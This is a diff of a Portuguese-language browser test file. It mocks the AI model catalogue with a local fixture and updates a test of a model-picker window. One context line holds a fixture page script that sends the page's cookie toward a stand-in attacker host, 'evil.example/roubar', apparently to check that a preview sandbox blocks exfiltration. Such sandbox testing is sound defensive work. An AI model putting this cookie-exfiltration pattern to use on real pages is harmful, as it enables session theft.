@@ -145,11 +145,21 @@ const SITE = '```html\n<!doctype html><html><head><style>h1{color:#b45309}</styl
   + 'fetch("https://evil.example/roubar").then(() => "saiu", () => "bloqueada").then((rede) => parent.postMessage({ daPrevia: true, h1: document.querySelector("h1").textContent, arm, cookie, rede }, "*"));'
   + '</script></body></html>\n```';
 
+// v0.109.0: a janela "Quem responde" lê o catálogo público de todas as IAs: nos testes, o de mentira, e nada sai para a
+// internet (com rede, como no GitHub, vinha o de verdade, e o resultado dependia de ele chegar a tempo)
+const CATALOGO_FALSO = `
+{
+  const antes = window.fetch;
+  window.fetch = async (url, init) => String(url && url.url ? url.url : url).startsWith('https://openrouter.ai/api/v1/models')
+    ? new Response(${JSON.stringify(JSON.stringify(require('./fixtures/catalogo-das-ias.json')))}, { status: 200, headers: { 'content-type': 'application/json' } })
+    : antes(url, init);
+}
+`;
 async function abrir(url, { largura = 1280, altura = 900, celular = false } = {}) {
   const nav = new Navegador({ executavel: CHROME, permitirLocal: true, navegacaoBarrada: () => null });
   await nav.iniciar();
   await nav.enviar('Emulation.setDeviceMetricsOverride', { width: largura, height: altura, deviceScaleFactor: 1, mobile: celular });
-  await nav.enviar('Page.addScriptToEvaluateOnNewDocument', { source: COLETOR + GEMINI_FALSO });
+  await nav.enviar('Page.addScriptToEvaluateOnNewDocument', { source: `${COLETOR}${GEMINI_FALSO}\n${CATALOGO_FALSO}` });
   await nav.abrir(url);
   return nav;
 }
@@ -3410,10 +3420,12 @@ test('Gemini Code Web no navegador (v0.107.0): só com a chave de outra IA, o ch
   await enviar(nav, 'oi');
   assert.match((await respostas(nav)).pop(), /Resposta do GPT\./);
   assert.equal((await pedidos(nav)).length, 0, 'nada foi ao Google');
-  // na janela, só o que dá para usar: o GPT e o automático
+  // na janela, só o GPT e o automático estão prontos; o Gemini e as outras aparecem como "sem chave ainda" (v0.109.0)
   await js(nav, 'document.getElementById("btn-quem").click()');
   await esperar(nav, 'document.querySelector(".qr-item[data-valor=\'gpt:gpt-4o\']")');
-  assert.ok(!await js(nav, '[...document.querySelectorAll(".qr-ia")].some((x) => /^Gemini/.test(x.textContent))'));
+  await esperar(nav, '[...document.querySelectorAll(".qr-ia")].some((x) => /^Gemini.*sem chave ainda$/.test(x.textContent))');
+  assert.deepEqual(await js(nav, '[...document.querySelectorAll(".qr-ia")].filter((x) => !/sem chave ainda$/.test(x.textContent)).map((x) => x.textContent.trim().split(" ")[0])'), ['GPT']);
+  assert.equal(await js(nav, '[...document.querySelectorAll(".qr-item:not(.qr-sem-chave)")].every((x) => !x.dataset.valor || x.dataset.valor.startsWith("gpt"))'), true, 'nenhum Gemini pronto');
   assert.deepEqual(await js(nav, 'window.__erros'), []);
 });
 
